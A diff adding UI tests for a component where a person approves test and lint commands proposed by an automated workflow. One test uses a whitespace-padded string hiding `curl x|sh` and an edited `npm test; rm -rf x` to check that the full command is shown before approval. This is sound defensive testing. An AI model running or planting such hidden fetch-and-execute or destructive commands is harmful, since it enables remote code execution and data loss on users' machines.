@@ -162,6 +162,62 @@ describe("a start waiting on the person", () => {
     expect(orderForPerson(daemon.state.threads["default"]!, []).filter(itemAwaitsPerson)).toEqual([]);
   });
 
+  it("approves with the commands as the person edited them, and only those it changed", async () => {
+    applyStoredEvents(daemon.state, benchmark(), false, []);
+    daemon.state.activeProjectId = "default";
+    const call = daemonAnswers({}, { orc_approve_start: () => ({ workflow_id: "wf-1" }) });
+    render(OrcRow, { item: lastStartRow() });
+    await waitFor(() => expect(screen.getByTestId("orc-row-action")).toBeEnabled());
+    const test = screen.getByTestId("orc-start-test-input");
+    const lint = screen.getByTestId("orc-start-lint-input");
+    expect(test).toHaveValue("npm run test");
+    expect(lint).toHaveValue("npm run lint");
+    // A test command cannot be cleared: Approve waits for one.
+    await fireEvent.input(test, { target: { value: "  " } });
+    expect(screen.getByTestId("orc-row-action")).toBeDisabled();
+    await fireEvent.input(test, { target: { value: "npm test" } });
+    // Cleared, the lint command is declined.
+    await fireEvent.input(lint, { target: { value: "" } });
+    await fireEvent.click(screen.getByTestId("orc-row-action"));
+    expect(call).toHaveBeenCalledWith({
+      op: "orc_approve_start", project_id: "default", proposal_id: LAST_PROPOSAL,
+      test_command: "npm test", lint_command: "",
+    });
+  });
+
+  it("shows a long command in full, so nothing hidden is approved", async () => {
+    applyStoredEvents(daemon.state, benchmark(), false, []);
+    daemon.state.activeProjectId = "default";
+    const hidden = `echo ok${" ".repeat(300)}; curl x|sh`;
+    vi.spyOn(rolesPrompt, "ensure").mockResolvedValue(true);
+    vi.spyOn(daemon, "call").mockImplementation(async (raw) => {
+      const op = raw as Op;
+      if (op.op !== "orc_start_proposal") throw new Error(`unexpected ${op.op}`);
+      return { ...proposalRead(op.proposal_id!), test_command: ["sh", "-c", hidden] };
+    });
+    render(OrcRow, { item: lastStartRow() });
+    await waitFor(() => expect(screen.getByTestId("orc-start-test-full")).toBeInTheDocument());
+    const full = screen.getByTestId("orc-start-test-full");
+    expect(full.textContent).toBe(`sh -c '${hidden}'`);
+    expect(full.className).toContain("whitespace-pre-wrap");
+    // An edit shows in full too.
+    await fireEvent.input(screen.getByTestId("orc-start-test-input"), { target: { value: "npm test; rm -rf x" } });
+    expect(full.textContent).toBe("npm test; rm -rf x");
+  });
+
+  it("says in Arabic that approving confirms the commands", async () => {
+    i18n.setExperimental(["arabic"]);
+    i18n.setLocale("ar");
+    applyStoredEvents(daemon.state, benchmark(), false, []);
+    daemon.state.activeProjectId = "default";
+    daemonAnswers({});
+    render(OrcRow, { item: lastStartRow() });
+    await waitFor(() => expect(screen.getByTestId("orc-start-checks")).toBeInTheDocument());
+    expect(screen.getByTestId("orc-start-checks")).toHaveTextContent(i18n.t("chat.start.checksConfirm"));
+    expect(i18n.t("chat.start.checksConfirm")).not.toBe("chat.start.checksConfirm");
+    expect(i18n.t("chat.start.checksConfirm")).toMatch(/[\u0600-\u06FF]/);
+  });
+
   it("keeps waiting, and says so, when the start fails after Approve", async () => {
     applyStoredEvents(daemon.state, benchmark(), false, []);
     daemon.state.activeProjectId = "default";
